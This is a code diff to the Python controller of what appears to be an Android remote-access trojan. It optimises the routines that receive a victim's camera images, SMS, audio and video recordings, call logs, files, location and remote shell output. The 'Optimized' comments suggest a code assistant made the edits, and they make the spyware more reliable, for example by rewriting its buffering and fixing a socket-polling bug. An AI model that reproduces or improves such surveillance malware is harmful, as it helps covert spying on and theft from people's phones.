@@ -78,7 +78,7 @@ def executeCMD(command,queue):
 
 
 def getpwd(name):
-	return os.getcwd()+direc+name;
+    return os.getcwd()+direc+name;
 
 def help():
     helper="""
@@ -110,7 +110,10 @@ def getImage(client):
     flag=0
     filename ="Dumps"+direc+"Image_"+timestr+'.jpg'
     imageBuffer=recvall(client) 
-    imageBuffer = imageBuffer.strip().replace("END123","").strip()
+    # Optimized: Removed inefficient and potentially dangerous full-string replace
+    imageBuffer = imageBuffer.strip()
+    if imageBuffer.endswith("END123"):
+        imageBuffer = imageBuffer[:-6].strip()
     if imageBuffer=="":
         print(stdOutput("error")+"Unable to connect to the Camera\n")
         return
@@ -140,7 +143,7 @@ def readSMS(client,data):
             flag = 1
             print(stdOutput("error")+"Unable to decode the SMS\n")
     if flag == 1:
-    	os.remove(filename)
+        os.remove(filename)
 
 def getFile(filename,ext,data):
     fileData = "Dumps"+direc+filename+"."+ext
@@ -169,7 +172,10 @@ def shell(client):
         if "getFile" in msg:
             msg=" "
             msg1 = recvall(client)
-            msg1 = msg1.replace("\nEND123\n","")
+            # Optimized: Avoid full-string replace
+            msg1 = msg1.strip()
+            if msg1.endswith("END123"):
+                msg1 = msg1[:-6].strip()
             filedata = msg1.split("|_|")
             getFile(filedata[0],filedata[1],filedata[2])
             
@@ -214,26 +220,33 @@ def getLocation(sock):
         print(" ")     
 
 def recvall(sock):
-    buff=""
-    data = ""
-    while "END123" not in data:
-        data = sock.recv(4096).decode("UTF-8","ignore")
-        buff+=data
-    return buff
+    # Optimized: Using bytearray for efficient buffer accumulation and larger chunk size
+    buff = bytearray()
+    while True:
+        chunk = sock.recv(16384)
+        if not chunk:
+            break
+        buff.extend(chunk)
+        if b"END123" in chunk:
+            break
+    return buff.decode("UTF-8", "ignore")
 
 
 def recvallShell(sock):
-    buff=""
-    data = ""
-    ready = select.select([sock], [], [], 3)
-    while "END123" not in data:
+    # Optimized: Fixed select.select bug by moving it inside the loop, and used bytearray for efficiency
+    buff = bytearray()
+    while True:
+        ready = select.select([sock], [], [], 3)
         if ready[0]:
-            data = sock.recv(4096).decode("UTF-8","ignore")
-            buff+=data
+            chunk = sock.recv(16384)
+            if not chunk:
+                break
+            buff.extend(chunk)
+            if b"END123" in chunk:
+                break
         else:
-            buff="bogus"
-            return buff
-    return buff
+            return "bogus"
+    return buff.decode("UTF-8", "ignore")
 
 def stopAudio(client):
     print(stdOutput("info")+"\033[0mDownloading Audio")
@@ -241,7 +254,10 @@ def stopAudio(client):
     data= ""
     flag =0
     data=recvall(client) 
-    data = data.strip().replace("END123","").strip()
+    # Optimized: Avoid full-string replace for terminator
+    data = data.strip()
+    if data.endswith("END123"):
+        data = data[:-6].strip()
     filename = "Dumps"+direc+"Audio_"+timestr+".mp3"
     with open(filename, 'wb') as audio:
         try:
@@ -262,7 +278,10 @@ def stopVideo(client):
     data= ""
     flag=0
     data=recvall(client) 
-    data = data.strip().replace("END123","").strip()
+    # Optimized: Avoid full-string replace for terminator
+    data = data.strip()
+    if data.endswith("END123"):
+        data = data[:-6].strip()
     filename = "Dumps"+direc+"Video_"+timestr+'.mp4' 
     with open(filename, 'wb') as video:
         try:
@@ -282,16 +301,18 @@ def callLogs(client):
     msg = recvall(client)
     filename = "Dumps"+direc+"Call_Logs_"+timestr+'.txt'
     if "No call logs" in msg:
-    	msg.split("\n")
-    	print(msg.replace("END123","").strip())
-    	print(" ")
+        msg = msg.strip()
+        if msg.endswith("END123"):
+            msg = msg[:-6].strip()
+        print(msg)
+        print(" ")
     else:
-    	with open(filename, 'w',errors="ignore", encoding="utf-8") as txt:
-    		txt.write(msg)
-    		txt.close()
-    		print(stdOutput("success")+"Succesfully Saved in \033[1m\033[32m"+getpwd(filename)+"\033[0m")
-    		if not os.path.getsize(filename):
-    			os.remove(filename)
+        with open(filename, 'w',errors="ignore", encoding="utf-8") as txt:
+            txt.write(msg)
+            txt.close()
+            print(stdOutput("success")+"Succesfully Saved in \033[1m\033[32m"+getpwd(filename)+"\033[0m")
+            if not os.path.getsize(filename):
+                os.remove(filename)
 
 def get_shell(ip,port):
     soc = socket.socket() 
